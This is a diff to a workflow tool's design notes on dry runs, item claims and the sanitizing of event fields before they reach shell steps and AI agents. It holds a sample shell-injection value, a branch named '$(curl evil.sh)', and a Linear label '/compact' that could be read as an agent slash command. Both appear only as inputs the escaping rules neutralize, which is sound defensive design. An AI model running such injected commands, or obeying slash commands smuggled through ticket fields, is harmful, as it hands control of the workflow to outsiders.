@@ -242,12 +242,16 @@ named `event`, of type `json`, without declaring it. This adds no line to the wo
 `test/architecture.test.mjs`.
 
 A dry run needs an event too. `sous check bugfix --dry-run --event <url or key>` builds it with the
-source's `get` and claims nothing.
+source's `get` and claims nothing. Its code steps get `SOUS_RUN_ID` as a run's steps do, so a
+`sous item claim` from one is a step's, not the person's. It gets the answer a real run would get,
+`item_taken` included, and writes no claim. An agent's dry run may hand `get` any URL, so a shipped
+source answers an item outside its watch (another repository, or a Linear team `watch.team` leaves
+out) with `matches: false` and no event, and the token never reads the agent that item's words.
 
 sous builds `args.event` from the source's event with these checks.
 
 - `key`, `id` and `kind` hold only letters, digits and `. _ - / : @ # +`, 200 characters at most,
-  and none starts with `-`, `+` or `#`.
+  and none starts with `-`, `+`, `#` or `/`.
   `at` is an ISO time. An event that fails this is a source error. sous logs it, and the cursor
   does not move.
 - `url` is an `https://` address of the same characters plus `%`, `=` and `?`, or sous leaves it
@@ -255,14 +259,15 @@ sous builds `args.event` from the source's event with these checks.
   host and opens another, and a `url` that holds a credential `redactKnownCredentials` would hide.
 - `actor.trust` is `self`, `member`, `outside` or `bot`, and anything else becomes `unknown`.
 - `actor.name` keeps the same characters plus `[` and `]`. sous writes every other character,
-  `%` too, and a leading `-`, `+` or `#`, as the `%XX` escapes of its UTF-8 bytes, so `Jane Doe` reaches
+  `%` too, and a leading `-`, `+`, `#` or `/`, as the `%XX` escapes of its UTF-8 bytes, so `Jane Doe` reaches
   the run as `Jane%20Doe`. No two names come out the same. A name longer than 200 characters is
   cut and ends in `%%`. sous checks a claim's event again when it starts the run, and keeps the
   name as the claim holds it, so the run gets it written once.
 - `item` holds numbers of zero or more, booleans, and strings of the same character set up to 200 characters, or
-  lists of those. sous replaces every other character, and a leading `-`, `+` or `#`, with `_`. A branch named
+  lists of those. sous replaces every other character, and a leading `-`, `+`, `#` or `/`, with `_`. A branch named
   `$(curl evil.sh)` reaches the workflow as `__curl_evil.sh_`, and one named `#skip` as `_skip`,
-  so a shell never reads the rest of a command as a comment.
+  so a shell never reads the rest of a command as a comment. A Linear label named `/compact`
+  reaches it as `_compact`, so an agent never reads a prompt that starts with it as a slash command.
 - `text` holds strings. sous removes control characters and every character Unicode shows as
   nothing, such as zero-width ones, direction marks and overrides, tag characters and variation
   selectors. Line breaks and tabs stay.
@@ -618,7 +623,7 @@ A start that does not come from the trigger:
 | 18 | `sous resume`, `sous rerun --reuse`, `sous account use`, the service's resume after a crash or a usage limit. | A resume goes on with the same run, so no second run exists. A run whose item has a later run in `again` never resumes. A run's items are the item of its event and each key its steps claimed with `sous item claim`, which sous notes beside the run's record before it makes the claim. The service and `sous account use` skip it, `sous resume` refuses it with `item_taken`, and so does the worker of any start or resume, whatever launched it. A round never launches a trigger's run again once the person replaced it by hand, also when its first worker died before its first state or a crash cut the round after the launch. `sous rerun --reuse` is a rerun, so 17 applies. |
 | 19 | A workflow with `on` is started with no event. | `event` is a required input, so the start fails. |
 | 20 | A run calls a workflow with `on` through `workflow()`. | It runs inside the calling run, so it is that run's work. If the caller found the item by itself, see 21. |
-| 21 | Another workflow finds the same items by its own means. The example `factory` reads tickets on a schedule, or an agent types `sous run ticket --ticket "fix ENG-45"`. | sous cannot see that free text names an item. `sous item claim <key>` gives a workflow the same claim: exit 0 when the caller's run got the key or holds it already, exit 66 with `item_taken` otherwise. A workflow that works on outside items calls it first. A workflow that does neither leaves this path open. |
+| 21 | Another workflow finds the same items by its own means. The example `factory` reads tickets on a schedule, or an agent types `sous run ticket --ticket "fix ENG-45"`. | sous cannot see that free text names an item. `sous item claim <key>` gives a workflow the same claim: exit 0 when the caller's run got the key or holds it already, exit 66 with `item_taken` otherwise. The URL it takes passes the checks of an event's `url`, or the call is refused. A workflow that works on outside items calls it first. A workflow that does neither leaves this path open. |
 
 State that goes missing:
 
